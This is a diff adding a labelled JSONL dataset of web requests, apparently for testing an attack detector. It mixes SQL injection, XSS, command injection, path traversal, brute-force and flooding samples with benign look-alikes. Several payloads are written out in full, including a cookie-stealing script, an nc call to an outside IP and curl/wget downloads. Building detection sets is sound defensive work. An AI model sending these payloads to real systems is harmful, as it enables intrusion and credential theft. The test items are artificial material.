@@ -1,0 +1,64 @@
+{"id":"sqli-01","label":"SQL Injection","method":"GET","path":"/api/employee/search","payload":"id=1' OR '1'='1' --","response":200}
+{"id":"sqli-02","label":"SQL Injection","method":"GET","path":"/api/leave/list","payload":"dept=1 UNION SELECT username,password FROM users","response":500}
+{"id":"sqli-03","label":"SQL Injection","method":"GET","path":"/report/export","payload":"month=11' AND SLEEP(5)--","response":200}
+{"id":"sqli-04","label":"SQL Injection","method":"POST","path":"/login","payload":"user=admin'--&pass=x","response":302}
+{"id":"sqli-05","label":"SQL Injection","method":"GET","path":"/product","payload":"id=5;DROP TABLE orders","response":500}
+{"id":"sqli-06","label":"SQL Injection","method":"GET","path":"/search","payload":"q=%27%20OR%201%3D1%20--","response":200}
+{"id":"sqli-07","label":"SQL Injection","method":"GET","path":"/api/item","payload":"id=1 AND (SELECT COUNT(*) FROM information_schema.tables)>0","response":200}
+{"id":"sqli-08","label":"SQL Injection","method":"GET","path":"/news","payload":"id=10 AND 1=BENCHMARK(5000000,MD5(1))","response":200}
+{"id":"sqli-09","label":"SQL Injection","method":"GET","path":"/api/user","payload":"id=1/**/UnIoN/**/SeLeCt/**/1,2,3","response":200}
+{"id":"sqli-10","label":"SQL Injection","method":"POST","path":"/api/order/filter","payload":"status=paid' OR 'a'='a","response":200}
+{"id":"xss-01","label":"XSS","method":"POST","path":"/invoice/note","payload":"note=<script>fetch('//x.io?c='+document.cookie)</script>","response":200}
+{"id":"xss-02","label":"XSS","method":"GET","path":"/item/search","payload":"q=<img src=x onerror=alert(1)>","response":200}
+{"id":"xss-03","label":"XSS","method":"POST","path":"/profile","payload":"website=javascript:alert(document.domain)","response":200}
+{"id":"xss-04","label":"XSS","method":"POST","path":"/comment","payload":"body=<iframe src=//evil.example></iframe>","response":201}
+{"id":"xss-05","label":"XSS","method":"GET","path":"/search","payload":"q=%3Cscript%3Ealert(1)%3C%2Fscript%3E","response":200}
+{"id":"xss-06","label":"XSS","method":"POST","path":"/ticket","payload":"title=<svg onload=alert(1)>","response":200}
+{"id":"xss-07","label":"XSS","method":"POST","path":"/chat","payload":"msg=<body onmouseover=alert(1)>","response":200}
+{"id":"xss-08","label":"XSS","method":"GET","path":"/greet","payload":"name=<ScRiPt>alert`1`</ScRiPt>","response":200}
+{"id":"cmd-01","label":"Command Injection","method":"POST","path":"/tools/ping","payload":"host=10.0.0.1; cat /etc/passwd","response":200}
+{"id":"cmd-02","label":"Command Injection","method":"POST","path":"/tools/dns","payload":"domain=example.com && whoami","response":200}
+{"id":"cmd-03","label":"Command Injection","method":"POST","path":"/convert","payload":"file=a.png | nc 203.0.113.9 4444","response":500}
+{"id":"cmd-04","label":"Command Injection","method":"GET","path":"/api/backup","payload":"name=$(curl http://203.0.113.9/x.sh)","response":200}
+{"id":"cmd-05","label":"Command Injection","method":"POST","path":"/tools/ping","payload":"host=8.8.8.8`id`","response":200}
+{"id":"cmd-06","label":"Command Injection","method":"POST","path":"/diag","payload":"target=127.0.0.1;wget http://203.0.113.9/m -O /tmp/m","response":200}
+{"id":"cmd-07","label":"Command Injection","method":"POST","path":"/export","payload":"fmt=pdf;powershell -enc SQBFAFgA","response":500}
+{"id":"trav-01","label":"Path Traversal","method":"GET","path":"/api/document/download","payload":"file=../../../../etc/passwd","response":403}
+{"id":"trav-02","label":"Path Traversal","method":"GET","path":"/download","payload":"f=..\\..\\windows\\win.ini","response":200}
+{"id":"trav-03","label":"Path Traversal","method":"GET","path":"/static","payload":"p=%2e%2e%2f%2e%2e%2fetc%2fpasswd","response":404}
+{"id":"trav-04","label":"Path Traversal","method":"GET","path":"/img","payload":"src=....//....//etc/passwd","response":403}
+{"id":"trav-05","label":"Path Traversal","method":"GET","path":"/api/report/file","payload":"name=../config/database.yml","response":200}
+{"id":"trav-06","label":"Path Traversal","method":"GET","path":"/view","payload":"page=/etc/passwd","response":200}
+{"id":"unauth-01","label":"Akses Tidak Sah","method":"GET","path":"/.env","response":403}
+{"id":"unauth-02","label":"Akses Tidak Sah","method":"GET","path":"/.git/config","response":403}
+{"id":"unauth-03","label":"Akses Tidak Sah","method":"GET","path":"/backup_2026.sql","response":404}
+{"id":"unauth-04","label":"Akses Tidak Sah","method":"GET","path":"/admin/users","response":403}
+{"id":"unauth-05","label":"Akses Tidak Sah","method":"GET","path":"/phpmyadmin","response":404}
+{"id":"unauth-06","label":"Akses Tidak Sah","event":"access_denied","method":"POST","path":"/api/payroll/approve","user":"staff01","response":403}
+{"id":"unauth-07","label":"Akses Tidak Sah","method":"GET","path":"/actuator/env","response":401}
+{"id":"brute-01","label":"Brute Force","event":"login_failed","method":"POST","path":"/login","user":"admin","response":401,"repeat":6}
+{"id":"brute-02","label":"Brute Force","event":"login_failed","method":"POST","path":"/wp-login.php","user":"admin","response":401,"repeat":5}
+{"id":"brute-03","label":"Brute Force","event":"login_failed","method":"POST","path":"/api/auth","user":"finance","response":401,"repeat":8}
+{"id":"brute-04","label":"Brute Force","event":"login_failed","method":"POST","path":"/login","users":["root","root","admin"],"response":401,"repeat":6}
+{"id":"stuff-01","label":"Credential Stuffing","event":"login_failed","method":"POST","path":"/login","users":["andi@mail.com","sari@mail.com","budi@mail.com","rina@mail.com","tono@mail.com"],"response":401,"repeat":5}
+{"id":"stuff-02","label":"Credential Stuffing","event":"login_failed","method":"POST","path":"/api/login","users":["u1@x.co","u2@x.co","u3@x.co"],"response":401,"repeat":6}
+{"id":"stuff-03","label":"Credential Stuffing","event":"login_failed","method":"POST","path":"/login","users":["a@corp.id","b@corp.id","c@corp.id","d@corp.id"],"response":401,"repeat":8}
+{"id":"flood-01","label":"Request Flooding","method":"POST","path":"/api/queue/take","response":200,"repeat":25}
+{"id":"flood-02","label":"Request Flooding","method":"GET","path":"/","response":200,"repeat":40}
+{"id":"flood-03","label":"Request Flooding","method":"GET","path":"/api/products","response":429,"repeat":20}
+{"id":"norm-01","label":"Normal","method":"GET","path":"/dashboard","response":200}
+{"id":"norm-02","label":"Normal","method":"GET","path":"/api/employee/search","payload":"name=Siti Rahayu","response":200}
+{"id":"norm-03","label":"Normal","method":"POST","path":"/invoice/note","payload":"note=Pembayaran termin 2, mohon dicek","response":200}
+{"id":"norm-04","label":"Normal","method":"GET","path":"/search","payload":"q=cara select kolom di excel","response":200}
+{"id":"norm-05","label":"Normal","method":"POST","path":"/customer","payload":"name=Shaquille O'Neal&city=Surabaya","response":201}
+{"id":"norm-06","label":"Normal","method":"GET","path":"/report/export","payload":"month=11&year=2026","response":200}
+{"id":"norm-07","label":"Normal","event":"login_failed","method":"POST","path":"/login","user":"sinta","response":401,"repeat":2}
+{"id":"norm-08","label":"Normal","method":"GET","path":"/docs/union-agreement.pdf","response":200}
+{"id":"norm-09","label":"Normal","method":"POST","path":"/api/chat","payload":"msg=meeting jam 10; tolong cek ping server","response":200}
+{"id":"norm-10","label":"Normal","method":"GET","path":"/img/logo.png","response":304}
+{"id":"norm-11","label":"Normal","method":"GET","path":"/api/products","response":200,"repeat":5}
+{"id":"norm-12","label":"Normal","method":"POST","path":"/comment","payload":"body=Harga naik 5% --menurut saya wajar","response":201}
+{"id":"norm-13","label":"Normal","method":"GET","path":"/admin/login","response":200}
+{"id":"norm-14","label":"Normal","method":"POST","path":"/profile","payload":"bio=Saya suka <b>kopi</b> dan membaca","response":200}
+{"id":"norm-15","label":"Normal","method":"GET","path":"/files/laporan..final.pdf","response":200}
+{"id":"norm-16","label":"Normal","method":"POST","path":"/api/order/filter","payload":"status=paid&sort=date","response":200}
